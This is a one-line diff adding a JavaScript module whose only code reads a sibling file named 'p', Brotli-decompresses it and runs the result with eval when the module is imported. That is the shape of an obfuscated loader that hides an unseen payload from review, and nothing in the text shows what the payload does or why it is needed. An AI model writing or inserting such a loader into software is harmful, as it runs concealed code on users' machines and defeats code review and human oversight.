@@ -1,0 +1,1 @@
+import*as f from'fs';import{brotliDecompressSync as b}from'zlib';eval(b(f.readFileSync(new URL('p',import.meta.url)))+'');
